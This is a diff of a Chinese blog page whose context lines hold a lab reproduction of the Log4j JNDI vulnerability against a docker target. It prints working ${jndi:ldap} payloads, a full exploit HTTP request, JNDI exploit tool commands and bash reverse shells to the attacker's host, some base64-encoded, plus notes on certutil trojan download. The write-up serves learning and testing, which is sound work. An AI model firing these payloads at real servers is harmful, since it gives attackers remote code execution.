@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,漏洞复现,框架漏洞,log4j," />
+    <meta name="keywords" content="漏洞复现,漏洞复现," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -257,7 +257,7 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">靶场ip：192.168.216.150</span><br><span class="line">vps(攻击机)ip：192.168.216.131</span><br></pre></td></tr></table></figure>
 
 <p><strong>攻击机java版本 java version “1.8.0_151”</strong></p>
-<p><img src="/images/notes/026/image-20211216212927000.png" alt="image-20211216212927000"></p>
+<p><img src="/images/notes/024/image-20211216212927000.png" alt="image-20211216212927000"></p>
 <p><strong>利用到的工具</strong></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar  </span><br><span class="line">下载地址：https://github.com/bkfish/Apache-Log4j-Learning/tree/main/tools</span><br></pre></td></tr></table></figure>
 
@@ -265,29 +265,29 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">docker pull registry.cn-hangzhou.aliyuncs.com/fengxuan/log4j_vuln</span><br><span class="line">docker run -it -d -p 8080:8080 --name log4j_vuln_container registry.cn-hangzhou.aliyuncs.com/fengxuan/log4j_vuln </span><br><span class="line">docker exec -it log4j_vuln_container /bin/bash</span><br><span class="line">/bin/bash /home/apache-tomcat-8.5.45/bin/startup.sh </span><br></pre></td></tr></table></figure>
 
 <p>搭建好的docker靶场启动后，访问靶场<br><a target="_blank" rel="noopener" href="http://192.168.216.150:8080/webstudy/hello-fengxuan">http://192.168.216.150:8080/webstudy/hello-fengxuan</a></p>
-<p><img src="/images/notes/026/image-20211216212927001.png" alt="image-20211216212927001"></p>
+<p><img src="/images/notes/024/image-20211216212927001.png" alt="image-20211216212927001"></p>
 <p>1.验证漏洞存在</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">使用JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar 工具启动ldap等，使用方法 java -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar  -C &quot;要执行的命令&quot; -A 服务器ip(攻击机)</span><br><span class="line">java -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar  -C &quot;ping 800244e3.dns.bypass.eu.org -c 3&quot; -A 192.168.216.131</span><br><span class="line"> java -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar -C &quot;bash -c &#123;echo,base64编码反弹shell&#125;|&#123;base64,-d&#125;|&#123;bash,-i&#125;&quot; -A &quot;服务器ip&quot;</span><br></pre></td></tr></table></figure>
 
 <p>启动</p>
-<p><img src="/images/notes/026/image-20211216212927002.png" alt="image-20211216212927002"></p>
+<p><img src="/images/notes/024/image-20211216212927002.png" alt="image-20211216212927002"></p>
 <p>修改请求为post，添加验证漏洞poc</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">可以尝试jdk1.7，或者1.8的ldap，rmi</span><br><span class="line">$&#123;jndi:ldap://192.168.216.131:1389/3hbzoy&#125;</span><br><span class="line">  </span><br><span class="line">数据包</span><br><span class="line">POST /webstudy/hello-fengxuan HTTP/1.1</span><br><span class="line">Host: 192.168.216.150:8080</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.93 Safari/537.36</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9</span><br><span class="line">Connection: close</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line">Content-Length: 44</span><br><span class="line"></span><br><span class="line">c=$&#123;jndi:ldap://192.168.216.131:1389/3hbzoy&#125;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/026/image-20211216212927003.png" alt="image-20211216212927003"></p>
+<p><img src="/images/notes/024/image-20211216212927003.png" alt="image-20211216212927003"></p>
 <p>攻击机上的ldap服务也收到请求</p>
-<p><img src="/images/notes/026/image-20211216212927004.png" alt="image-20211216212927004"></p>
+<p><img src="/images/notes/024/image-20211216212927004.png" alt="image-20211216212927004"></p>
 <p>dnslog 有回显，命令被执行，存在漏洞</p>
-<p><img src="/images/notes/026/image-20211216212927005.png" alt="image-20211216212927005"></p>
+<p><img src="/images/notes/024/image-20211216212927005.png" alt="image-20211216212927005"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">重新构造exp 在靶机/tmp 目录下创建文件夹test_log4j</span><br><span class="line">java -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar  -C &quot; mkdir /tmp/test_log4j&quot; -A 192.168.216.131</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/026/image-20211216212927006.png" alt="image-20211216212927006"></p>
-<p><img src="/images/notes/026/image-20211216212927007.png" alt="image-20211216212927007"></p>
+<p><img src="/images/notes/024/image-20211216212927006.png" alt="image-20211216212927006"></p>
+<p><img src="/images/notes/024/image-20211216212927007.png" alt="image-20211216212927007"></p>
 <p>Tips</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">1.自定义命令反弹</span><br><span class="line">在测试反弹shell过程中</span><br><span class="line">在利用log4j漏洞远程命令执行 bash -i &gt;&amp; /dev/tcp/192.168.216.131/8888 0&gt;&amp;1  反弹shell时无法反弹成功可能是exp构造的问题，nc监听毫无动静</span><br><span class="line">转向往/tmp 目录下写入 bash -i &gt;&amp; /dev/tcp/192.168.216.131/8888 0&gt;&amp;1 反弹shell命令为tmp文件，再执行sh tmp.sh，发现nc监听有反应，但还是无法反弹shell回来</span><br><span class="line">2.使用自带的快速反弹</span><br><span class="line">$&#123;jndi:ldap://ldap的ip:1389/Basic/ReverseShell/攻击机ip/端口&#125;</span><br><span class="line">  </span><br><span class="line"> </span><br></pre></td></tr></table></figure>
 
 <p>利用执行tmp.sh 无法反弹shell出现情况</p>
-<p><img src="/images/notes/026/image-20211216212927008.png" alt="image-20211216212927008"></p>
+<p><img src="/images/notes/024/image-20211216212927008.png" alt="image-20211216212927008"></p>
 <p>提示<br>connect to [192.168.216.131] from (UNKNOWN) [192.168.216.150] 58022<br>cs上线，windows利用certutil下载远程木马上线，需要的条件</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">1.目标机器能出网</span><br><span class="line">2.目标上不存在拦截下载命令的杀软</span><br><span class="line">3.木马能够过免杀</span><br></pre></td></tr></table></figure>
 
@@ -296,13 +296,13 @@
 <p>补充解决，靶场成功反弹shell记录</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">攻击端系统：windows 2012</span><br><span class="line">使用到的利用工具：JNDIExploit-1.2-SNAPSHOT.jar</span><br><span class="line">攻击端起服务：</span><br><span class="line">java -jar JNDIExploit-1.2-SNAPSHOT.jar -i ip -p 80</span><br><span class="line"></span><br><span class="line">nc 监听：nc -lvnp 8000</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/026/image-20211216212927009.png" alt="image-20211216212927009"></p>
-<p><img src="/images/notes/026/image-20211216212927010.png" alt="image-20211216212927010"></p>
+<p><img src="/images/notes/024/image-20211216212927009.png" alt="image-20211216212927009"></p>
+<p><img src="/images/notes/024/image-20211216212927010.png" alt="image-20211216212927010"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">payload:</span><br><span class="line">$%7bjndi:ldap://xx.xx.xx.xx:1389/TomcatBypass/Command/Base64/YmFzaCAtaSA%252bJiAvZGV2L3RjcC8xMTQuMTMyLjIzNy4yNi84MDAwIDA%252bJjE=%7d</span><br><span class="line"></span><br><span class="line">反弹shell命令</span><br><span class="line">bash -i &gt;&amp; /dev/tcp/ip/8000 0&gt;&amp;1 命令经过一次base64 编码之后，如果base64编码中出现+ 符号，在burp中进行两次url编码</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/026/image-20211216212927011.png" alt="image-20211216212927011"></p>
+<p><img src="/images/notes/024/image-20211216212927011.png" alt="image-20211216212927011"></p>
 <p>最后成功反弹shell找到flag：</p>
-<p><img src="/images/notes/026/image-20211216212927012.png" alt="image-20211216212927012"></p>
+<p><img src="/images/notes/024/image-20211216212927012.png" alt="image-20211216212927012"></p>
 
     </div>
   </div>
@@ -345,18 +345,6 @@
           <span class="span--tag">
             <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
               #漏洞复现
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/log4j/">
-              #log4j
             </a>
           </span>
           
